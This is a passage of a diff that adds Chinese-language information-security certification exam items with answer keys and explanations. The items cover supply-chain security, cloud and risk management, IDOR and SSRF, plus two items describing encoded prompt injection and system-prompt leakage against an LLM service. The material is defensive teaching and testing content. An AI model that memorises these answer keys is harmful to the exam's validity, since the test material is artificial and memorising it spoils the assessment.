+          "text": "使用簡訊 OTP（SMS OTP）作為唯一的無密碼驗證手段"
+        },
+        {
+          "id": "opt_c",
+          "text": "整合 Passkeys（通行密鑰）技術，允許私鑰在使用者信任的裝置生態系（如 iCloud Keychain, Google Password Manager）中同步"
+        },
+        {
+          "id": "opt_d",
+          "text": "依然保留傳統密碼作為備援，且不限制密碼複雜度，以免使用者忘記"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_c"
+      ],
+      "explanation": "FIDO2/WebAuthn 與 Passkeys 以公鑰密碼學取代共用密碼且抗釣魚；簡訊 OTP 易遭攔截與 SIM 交換，不宜作為唯一手段。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_21",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 3】情境如附圖所示。在此事件中，攻擊者利用的是供應鏈中的哪一個環節？傳統的靜態應用程式安全測試（SAST）為何可能無法偵測此類威脅？下列描述何者最「不」適切？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "環節：原始碼儲存庫（Source Code Repository）；原因：SAST 可能無法掃描第三方函式庫的二進位碼"
+        },
+        {
+          "id": "opt_b",
+          "text": "環節：相依性管理（Dependency Management）；原因：SAST 主要分析自家撰寫的程式碼邏輯，而非第三方套件的完整行為"
+        },
+        {
+          "id": "opt_c",
+          "text": "環節：執行環境（Runtime）；原因：SAST 只能在測試環境運作"
+        },
+        {
+          "id": "opt_d",
+          "text": "環節：容器映像檔儲存庫（Container Registry）；原因：SAST 可能無法支援 Docker 映像檔格式"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "官方答案 C：惡意版本經相依性拉取進入建置，SAST 分析自家原始碼、難以偵測第三方套件行為；稱環節為執行環境且 SAST 只能在測試環境運作最不適切。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "3"
+    },
+    {
+      "id": "q_intermediate_115-2_o_22",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 3】情境如附圖所示。為了在惡意套件進入建置流程前就將其阻斷，下列何種架構設計最能兼顧安全性與實務效益？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "建立私有的套件代理伺服器（Artifact Repository，如 Nexus/Artifactory），並配置「隔離區」策略，新版本套件需經掃描與數日觀察期後才開放拉取"
+        },
+        {
+          "id": "opt_b",
+          "text": "在防火牆封鎖所有連往 npmjs.com 的流量，強制開發團隊自行重新開發所需功能"
+        },
+        {
+          "id": "opt_c",
+          "text": "增加單元測試的覆蓋率至 100%，確保所有功能邏輯都被驗證"
+        },
+        {
+          "id": "opt_d",
+          "text": "僅允許開發人員在本地電腦下載套件，確認無毒後再手動上傳至 CI 伺服器"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "私有套件代理加隔離觀察期可在惡意新版本擴散前攔截，同時保留正常開發流程；全面封鎖或手動上傳成本高且不可靠。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "3"
+    },
+    {
+      "id": "q_intermediate_115-2_o_23",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 3】情境如附圖所示。假設惡意容器已在 Kubernetes 中啟動，下列何種「執行期（Runtime）」防禦機制能最快發現並阻斷異常的對外連線（C2 連線或礦池連線）？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "啟用容器的自動重新啟動策略（Restart Policy: Always）"
+        },
+        {
+          "id": "opt_b",
+          "text": "每週定期進行滲透測試"
+        },
+        {
+          "id": "opt_c",
+          "text": "使用雲端廠商提供的 DDoS 防護服務"
+        },
+        {
+          "id": "opt_d",
+          "text": "在 K8s 叢集內實施網路策略（Network Policies），採「白名單」模式，預設拒絕所有未經定義的對外連線（Egress Traffic）"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "白名單式 NetworkPolicy 預設拒絕未定義的 egress，可直接阻斷礦池與 C2 連線，是執行期最即時的網路層防禦。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "3"
+    },
+    {
+      "id": "q_intermediate_115-2_o_24",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "【題組 3】情境如附圖所示。針對此事件，資安長決定重新檢視 CI/CD Pipeline 的安全性。根據 SLSA（Supply-chain Levels for Software Artifacts）框架，下列哪些措施有助於確保建置過程的安全性？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "服務建置過程必須是短暫且存在隔離的環境，避免遭持續性植入後門"
+        },
+        {
+          "id": "opt_b",
+          "text": "所有的建置輸出物（Artifacts）必須由建置服務自動簽章（Provenance），證明「什麼內容」由「哪個系統」在「何時」建置"
+        },
+        {
+          "id": "opt_c",
+          "text": "開放所有開發人員擁有 CI/CD Pipeline 配置檔的寫入權限，以利快速除錯"
+        },
+        {
+          "id": "opt_d",
+          "text": "確保建置腳本（Build Script）本身受到版本控制與程式碼審查保護"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_b",
+        "opt_d"
+      ],
+      "explanation": "SLSA 強調隔離短暫的建置環境、產出物來源證明（provenance）與建置定義受版本控制審查；開放 pipeline 寫入權限反而擴大攻擊面。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "3"
+    },
+    {
+      "id": "q_intermediate_115-2_o_25",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "邊緣運算（Edge Computing）將資料處理從中心雲端推向網路邊緣的設備端，這帶來了新的安全挑戰。下列何者是邊緣運算最獨特的資安風險？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "網路核心骨幹的頻寬不足問題"
+        },
+        {
+          "id": "opt_b",
+          "text": "資料在中心雲端進行大規模運算時的隱私問題"
+        },
+        {
+          "id": "opt_c",
+          "text": "廣泛分佈且缺乏實體保護的邊緣節點，更容易遭受竄改與攻擊"
+        },
+        {
+          "id": "opt_d",
+          "text": "中心雲端的資料中心可能遭受實體入侵"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "邊緣節點分散部署於實體保護薄弱的場域，易遭竄改、竊取與未授權存取，這是相較集中式雲端最獨特的風險。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_26",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某金融機構採用混合雲架構，針對雲端服務提供者與客戶間的「共用責任模型（Shared Responsibility Model）」。在 SaaS 模式下，下列何項資安責任明確屬於客戶端（企業本身）必須負責的範疇？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "設定身分存取管理策略與資料的分類分級保護"
+        },
+        {
+          "id": "opt_b",
+          "text": "確保底層實體資料中心的門禁管制與電力備援"
+        },
+        {
+          "id": "opt_c",
+          "text": "管理雲端網路基礎設施的實體路由器與交換器"
+        },
+        {
+          "id": "opt_d",
+          "text": "維護虛擬化層（Hypervisor）的安全修補程式更新"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "不論何種服務模式，身分存取與資料分類保護始終是客戶責任；實體機房、網路設備與 hypervisor 則由供應商負責。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_27",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "一家金融機構正在進行年度風險評估，特別針對「生成式 AI 導入開發流程」此一新興議題。考量到委外開發之 AI 模型可能產出帶有安全漏洞的程式碼（如：不安全的資料庫查詢語法），此風險應歸類於下列何種類型，並應採取何種處理策略最為適切？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "法律合規風險；應透過購買網路保險來完全轉移"
+        },
+        {
+          "id": "opt_b",
+          "text": "供應鏈安全風險；應透過在持續整合與部署 CI/CD 流程中整合安全測試工具來減輕"
+        },
+        {
+          "id": "opt_c",
+          "text": "人力資源風險；應透過解僱使用 AI 的員工來消除"
+        },
+        {
+          "id": "opt_d",
+          "text": "實體安全風險；應透過加強機房門禁來規避"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "委外 AI 產出含漏洞程式碼屬供應鏈安全風險，應在 CI/CD 整合 SAST、SCA 等安全測試以降低風險，而非僅靠保險轉移。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_28",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "企業評估將核心資料庫遷移至公有雲。為了符合 NIST 風險管理框架中「持續監控（Monitor）」步驟的要求，下列哪些措施是必須執行的？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "持續監控雲端組態設定（CSPM），確保未發生錯誤配置（Misconfiguration）"
+        },
+        {
+          "id": "opt_b",
+          "text": "定期審查雲端服務提供者的 SOC 2 或 ISO 27001 稽核報告"
+        },
+        {
+          "id": "opt_c",
+          "text": "僅在系統上線前進行一次性的弱點掃描與滲透測試"
+        },
+        {
+          "id": "opt_d",
+          "text": "建立自動化機制，當偵測到未授權的變更時發出告警或自動修復"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_b",
+        "opt_d"
+      ],
+      "explanation": "持續監控要求 CSPM 組態監控、定期審查供應商稽核報告與未授權變更的自動告警修復；一次性上線前測試不符合「持續」精神。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_29",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 4】情境如附圖所示，資安團隊在為新導入的「AI 網路行銷數據分析系統」進行風險識別時，需要釐清各個安全要素。關於該系統的「威脅」、「弱點」與「風險」三者之間的關係，下列敘述何者最正確？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "當威脅可能利用系統、流程或人員上的弱點，並對資訊資產造成損害時，即形成須評估其發生可能性及影響程度的風險"
+        },
+        {
+          "id": "opt_b",
+          "text": "採用高階網路設備並配置充分防護資源後，應依防護措施的規劃完整度判定實際剩餘風險，並據以確認是否低於可接受門檻"
+        },
+        {
+          "id": "opt_c",
+          "text": "系統若存在尚未修補的軟體漏洞，須將該弱點直接視為應處置的風險，並以漏洞的技術嚴重程度作為整體風險等級"
+        },
+        {
+          "id": "opt_d",
+          "text": "AI 系統的弱點是可能對資訊資產造成損害的攻擊來源或事件，威脅則是系統設計、設定或管理上的缺陷，兩者結合後形成風險"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "風險是威脅利用弱點對資產造成損害的可能性與衝擊組合；弱點本身不等於風險，D 則把威脅與弱點定義互換。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "4"
+    },
+    {
+      "id": "q_intermediate_115-2_o_30",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 4】情境如附圖所示，在評估擴大後的「行銷分析部門」與新型「資訊機房」遭遇實體破壞（如機房火災或電力中斷）的風險時，團隊正在討論如何訂定風險的優先順序。下列哪一個組合最適合用來完整定義一個風險事件的「風險等級」？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "該風險事件在過去電商行業發生的「可能性（機率）」與其事件發生後對組織造成的「損害程度（衝擊度）」"
+        },
+        {
+          "id": "opt_b",
+          "text": "受影響資訊資產的「價值等級」，以及現行安全控制措施的建置與執行「成熟度」"
+        },
+        {
+          "id": "opt_c",
+          "text": "關鍵業務服務的「復原時間目標」，以及組織可容忍的「資料損失與中斷時間」"
+        },
+        {
+          "id": "opt_d",
+          "text": "相關威脅來源的「活動能力」，以及資訊系統弱點的技術「嚴重程度與可利用性」"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "風險等級由發生可能性與衝擊程度共同決定，兩者構成風險矩陣的兩軸；RTO/RPO 屬營運持續目標而非風險等級本身。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "4"
+    },
+    {
+      "id": "q_intermediate_115-2_o_31",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 4】情境如附圖所示，資安團隊正試圖透過計算，評估核心資通系統若遭遇外部勒索軟體攻擊，導致 AI 行銷數據中斷的「年度預估損失金額」。已知該 AI 行銷數據系統與相關核心資產的總價值為新台幣 2,000 萬元。根據情境分析，一旦遭遇勒索軟體成功加密，系統將面臨 30%的損失（包含營運中斷損失、品牌商譽受損與資料復原成本）。此外，評估該種攻擊在整體架構變更期間，發生的頻率大約為每 4 年發生 2 次。請問該系統因勒索軟體帶來的「年度預期損失金額」應為多少？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "1200 萬元"
+        },
+        {
+          "id": "opt_b",
+          "text": "300 萬元"
+        },
+        {
+          "id": "opt_c",
+          "text": "600 萬元"
+        },
+        {
+          "id": "opt_d",
+          "text": "150 萬元"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "單次預期損失 SLE＝2,000 萬×30%＝600 萬元，年發生率 ARO＝2/4＝0.5，年度預期損失 ALE＝600 萬×0.5＝300 萬元。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "4"
+    },
+    {
+      "id": "q_intermediate_115-2_o_32",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "【題組 4】情境如附圖所示，配合本次大規模的組織調整與 AI 服務導入，資安團隊必須向公司高階管理階層報告風險評鑑結果與對應的四種風險處置策略（風險規避、風險轉移、風險降低、風險接受）。關於這些策略在新架構環境下的實務應用，下列哪些敘述是正確且合規的？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "評估發現某項第三方 AI 數據分析工具存在無法修補且可能造成客戶個資外洩的重大缺陷，因此取消導入該工具並改採其他合規方案，此作法屬於「風險規避」的策略"
+        },
+        {
+          "id": "opt_b",
+          "text": "實施網路設備的區域隔離與防護佈署後，AI 系統的預期年度損失由 300 萬元降為 15 萬元，控制措施實施後仍然存在的風險，在管理上被稱為「剩餘風險」"
+        },
+        {
+          "id": "opt_c",
+          "text": "為了降低核心資通系統遭受大規模網路流量攻擊（DDoS）導致電商服務中斷的衝擊，團隊向保險公司投保了專門的資安險，這在風險管理上屬於「風險降低」"
+        },
+        {
+          "id": "opt_d",
+          "text": "經高階管理階層針對某一低風險事件（如特定公開行銷網頁的輕微非預期變更）核准採取「風險接受」策略，若持續維持既有控制措施並監控相關風險指標，該項處置應歸類為「風險降低」，而非「風險接受」"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_b"
+      ],
+      "explanation": "取消導入有重大缺陷的工具屬風險規避，控制後仍存的風險為剩餘風險；投保是風險轉移而非降低，經核准接受並監控仍屬風險接受。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "4"
+    },
+    {
+      "id": "q_intermediate_115-2_o_33",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某科技公司因資安人才短缺，難以維持一個龐大的內部資安維運團隊。為了在預算和人力有限的情況下最大化防禦效益，下列何項投資決策最為務實？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "要求所有開發人員輪流擔任一週的資安工程師"
+        },
+        {
+          "id": "opt_b",
+          "text": "購買市面上最昂貴的次世代防火牆（NGFW）"
+        },
+        {
+          "id": "opt_c",
+          "text": "優先採購託管式偵測與回應（Managed Detection and Response, MDR）服務"
+        },
+        {
+          "id": "opt_d",
+          "text": "投入所有預算開發自有的人工智慧防禦系統"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "人力不足時採購 MDR 可立即取得專業偵測與應變能力，效益遠高於單買設備或自建系統。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_34",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某製造業工廠欲將一組運行 Windows XP 的關鍵舊式機台連網以收集數據，但該系統已無法更新修補程式。在無法汰換設備的情況下，下列何項「補償性控制措施（Compensating Control）」最為適切？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "安裝市售最新版多種防毒軟體，並開啟即時雲端掃描功能"
+        },
+        {
+          "id": "opt_b",
+          "text": "接受此風險，並增加弱點掃描頻率至每小時一次"
+        },
+        {
+          "id": "opt_c",
+          "text": "為該機台購買高額資安保險，將勒索軟體攻擊的財務風險轉移"
+        },
+        {
+          "id": "opt_d",
+          "text": "實施嚴格的網路微切分，將機台置於獨立 VLAN 並僅開放特定 IP 與連接埠"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "無法修補的舊系統以微切分與最小化連通範圍作為補償控制，阻斷攻擊路徑；保險僅轉移財務損失，掃描無法修補漏洞。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_35",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "針對軟體供應鏈攻擊（如 Log4j 事件），企業決定導入軟體物料清單（SBOM）。請問 SBOM 在風險處理流程中，主要強化的資安韌性階段為何？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "轉移（Transfer）：將漏洞修補責任完全轉嫁給開源社群維護者"
+        },
+        {
+          "id": "opt_b",
+          "text": "識別（Identify）：能快速定位受漏洞影響的資產範圍，縮短曝險時間"
+        },
+        {
+          "id": "opt_c",
+          "text": "嚇阻（Deter）：透過法律聲明嚇阻駭客挖掘開源軟體漏洞"
+        },
+        {
+          "id": "opt_d",
+          "text": "復原（Recover）：能自動修復受損的二進位檔案與資料庫"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "SBOM 提供元件清單，讓組織在新漏洞公布時快速識別受影響資產，強化的是識別階段，不負責修復或責任轉移。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_36",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "資安團隊偵測到內部發生「特權帳號濫用」的高風險事件。為了長期降低此類風險，下列哪些管理與技術控制措施應納入改善計畫？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "實施最小權限原則，僅在需要時授權"
+        },
+        {
+          "id": "opt_b",
+          "text": "導入使用者與實體行為分析系統，建立行為基線以偵測異常"
+        },
+        {
+          "id": "opt_c",
+          "text": "強制所有特權操作必須進行全程側錄以便事後稽核"
+        },
+        {
+          "id": "opt_d",
+          "text": "允許特權帳號共用，以便在緊急狀況下多位管理員能互相支援"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_b",
+        "opt_c"
+      ],
+      "explanation": "最小權限、UEBA 行為基線與特權操作側錄稽核皆能降低濫用風險；共用特權帳號破壞責任歸屬，應禁止。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_37",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 5】情境如附圖所示。A 公司使用 LLM（Large Language Model）進行文字語言解析，採用線上的 AI 服務商之 API 訂閱方式，請問在風險識別的部份，下列何者較「不」適切？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "可將包含個人資料的內容傳送至線上 API"
+        },
+        {
+          "id": "opt_b",
+          "text": "先進行資產盤點後再進行風險識別"
+        },
+        {
+          "id": "opt_c",
+          "text": "AI 回應內容不得含公司機密商業資訊"
+        },
+        {
+          "id": "opt_d",
+          "text": "未分類分級的資料應該避免傳輸到雲端"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "將含個資內容直接送往外部 API 有外洩與法遵風險，須先分類分級、去識別化或取得適法依據，故最不適切。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "5"
+    },
+    {
+      "id": "q_intermediate_115-2_o_38",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 5】情境如附圖所示。A 公司使用 LLM（Large Language Model）進行文字語言解析，採用本地部署的 AI 運算方式，針對演算法模型的安全描述，下列何者較「不」適切？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "可能有被逆向工程反推演算法模型的風險"
+        },
+        {
+          "id": "opt_b",
+          "text": "可以透過檢核輸入資料，以過濾對演算法模型的攻擊"
+        },
+        {
+          "id": "opt_c",
+          "text": "必須注意演算法模型被偷竊的風險"
+        },
+        {
+          "id": "opt_d",
+          "text": "演算法已經編譯成可執行程式，可避免被逆向工程反推演算法模型的風險"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "編譯成可執行程式並不能阻止逆向工程，模型權重與邏輯仍可能被萃取或反推，該敘述最不適切。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "5"
+    },
+    {
+      "id": "q_intermediate_115-2_o_39",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 5】情境如附圖所示。A 公司使用 LLM（Large Language Model）進行文字語言解析，面對攻擊者使用多種語言或以 Base64、表情符號（emoji）等方式編碼惡意指令意圖攻擊及控制 AI 運算功能，下列何種預防措施「不」適當？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "限制模型行為，強制模型嚴格遵守上下文限制"
+        },
+        {
+          "id": "opt_b",
+          "text": "記錄所有輸入資料，並對高風險動作要求人工審核"
+        },
+        {
+          "id": "opt_c",
+          "text": "明確指定輸出格式，要求詳細的推理過程與來源引用"
+        },
+        {
+          "id": "opt_d",
+          "text": "透過網路防火牆進行風險轉移、風險分擔"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "提示詞注入發生在應用語意層，網路防火牆無法辨識編碼後還原的惡意指令，也談不上風險轉移，故不適當。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "5"
+    },
+    {
+      "id": "q_intermediate_115-2_o_40",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "【題組 5】情境如附圖所示。A 公司使用 LLM（Large Language Model）進行文字語言解析，面對系統提示詞洩漏（System Prompt Leakage）的風險，下列哪些事項需要特別留意？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "應用程式的系統提示詞可能洩露本應保持機密的敏感資訊或功能"
+        },
+        {
+          "id": "opt_b",
+          "text": "使用者可任意、大量提出遷移要求"
+        },
+        {
+          "id": "opt_c",
+          "text": "即使精確字詞未被揭露，攻擊者透過與系統互動、傳送訊息並觀察結果，幾乎可推斷出系統提示詞中存在的許多防線和格式限制"
+        },
+        {
+          "id": "opt_d",
+          "text": "攻擊者大量且持續地對 LLM API 發送密文請求"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_c"
+      ],
+      "explanation": "系統提示詞可能內含敏感資訊，且攻擊者可由互動回應推斷其防線與格式限制，兩者皆為提示詞洩漏的留意事項。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "5"
+    },
+    {
+      "id": "q_intermediate_115-2_p_1",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "下列何者最符合 MITRE ATT&CK 的橫向移動（Lateral Movement）技術？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "利用內部魚叉式網路釣魚獲得存取權"
+        },
+        {
+          "id": "opt_b",
+          "text": "繞過使用者帳戶控制（User Account Control, UAC）"
+        },
+        {
+          "id": "opt_c",
+          "text": "通過可卸除式磁碟進行通信"
+        },
+        {
+          "id": "opt_d",
+          "text": "使用 LLMNR/NBT-NS 下毒（Poisoning）及 SMB 中繼（Relay）"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "用已攻陷的內部帳號寄魚叉式釣魚信給同事，是在網路內擴散存取的橫向移動手法；UAC 繞過屬權限提升，LLMNR 下毒與 SMB 中繼屬憑證存取與蒐集。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_2",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "攻擊者利用跨站腳本攻擊（Cross-Site Scripting, XSS）竊取 Cookie，進而冒用使用者會話（Session），這種行為屬於下列何種威脅？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "網路竊聽（Sniffing）"
+        },
+        {
+          "id": "opt_b",
+          "text": "水坑攻擊（Watering Hole）"
+        },
+        {
+          "id": "opt_c",
+          "text": "身分偽造（Impersonation）"
+        },
+        {
+          "id": "opt_d",
+          "text": "權限提升（Privilege Escalation）"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "竊取工作階段識別碼後冒用他人身分行動，屬身分偽造（會話劫持）；並未提升權限等級，也不是被動竊聽。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_3",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某購物平台在進行系統架構優化時，發現會員查詢模組存在嚴重的「非授權資料存取」弱點，經分析是由於開發人員未在伺服器端對請求參數中的識別碼進行權限驗證所致。資安團隊在規劃該弱點的修補與風險緩解策略時，考量到系統的高可用性與長期維護成本，下列哪一項策略在資安防護與架構整合上屬於最適切的規劃？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "採用基於物件的存取控制機制，在應用程式伺服器端實施身分驗證後的物件級授權，驗證當前使用者是否具備該識別碼之存取權限"
+        },
+        {
+          "id": "opt_b",
+          "text": "建立一套自動化的弱點偵測系統，針對該模組進行週期性的滲透測試，一旦偵測到可存取的異常 ID，即透過系統自動封鎖該使用者的連線來源 IP"
+        },
+        {
+          "id": "opt_c",
+          "text": "在應用程式層部署 Web 應用程式防火牆（WAF），並將此類識別碼漏洞列入規則庫進行攔截，以在不更動原始程式碼的情況下快速緩解風險"
+        },
+        {
+          "id": "opt_d",
+          "text": "實施基於強制存取控制（MAC）的架構，將所有會員的存取請求強制進行安全標籤對應，並要求所有舊有模組必須重新設計以符合安全層級規範"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "IDOR/BOLA 的根本修法是伺服器端逐物件授權檢查；WAF 規則與封鎖 IP 只是緩解，MAC 全面改版成本過高且不對症。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_4",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "關於伺服器偽造請求（Server-Side Request Forgery，SSRF）的描述，下列哪些選項較為正確？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "此類弱點通常發生在跳轉網址或讀取特定網址圖片的參數沒有過濾內容，導致被攻擊者利用"
+        },
+        {
+          "id": "opt_b",
+          "text": "此類弱點無法用於掃描內網其他伺服器的 port，所以危害很小"
+        },
+        {
+          "id": "opt_c",
+          "text": "此類弱點可以用來讀取其他 URL 協議，例如 file://、ftp://、gopher://"
+        },
+        {
+          "id": "opt_d",
+          "text": "此類弱點無法用來掃描 127.0.0.1 或 localhost"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_c"
+      ],
+      "explanation": "SSRF 源於伺服器未過濾使用者提供的 URL，攻擊者可藉此存取內網服務、掃描連接埠，甚至利用 file://、gopher:// 等協議，故 B、D 錯誤。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_5",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 1】依題組情境，從弱點管理的角度來看，此事件暴露了該平台在哪個環節存在最嚴重的疏失？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "網站前端未能有效防禦跨網站指令碼（Cross-Site Scripting, XSS）攻擊"
+        },
+        {
+          "id": "opt_b",
+          "text": "未能對所有員工進行充分的社交工程防範演練"
+        },
+        {
+          "id": "opt_c",
+          "text": "公司的實體安全措施不足，導致機房被入侵"
+        },
+        {
+          "id": "opt_d",
+          "text": "缺乏對第三方服務與軟體元件的攻擊面管理（Attack Surface Management）與及時修補"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "事件源於第三方服務與軟體元件的弱點未被管理與及時修補，屬攻擊面管理疏失；與前端 XSS、社交工程演練或實體安全無直接關係。（答案經官方公告答案表核對一致）",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "1"
+    },
+    {
+      "id": "q_intermediate_115-2_p_6",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 1】依題組情境，身為平台的資安應變經理，在攻擊者入侵後，在容器映像檔儲存庫中污染基礎映像檔的行為，是近年來哪一種類型攻擊的典型手法？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "密碼噴灑攻擊（Password Spraying）"
+        },
+        {
+          "id": "opt_b",
+          "text": "中間人攻擊（Man-in-the-Middle, MitM）"
+        },
+        {
+          "id": "opt_c",
+          "text": "軟體供應鏈攻擊（Software Supply Chain Attack）"
+        },
+        {
+          "id": "opt_d",
+          "text": "阻斷服務攻擊（Denial-of-Service, DoS）"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "污染上游基礎映像檔、讓下游部署者自動取得惡意版本，是典型的軟體供應鏈攻擊。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "1"
+    },
+    {
+      "id": "q_intermediate_115-2_p_7",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 1】依題組情境，身為平台的資安應變經理，為了緊急恢復平台服務並清除所有受感染的容器，下列哪一項防護與應變實務在技術上最為即時且有效？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "要求雲端服務供應商出具一份完整的事件調查報告"
+        },
+        {
+          "id": "opt_b",
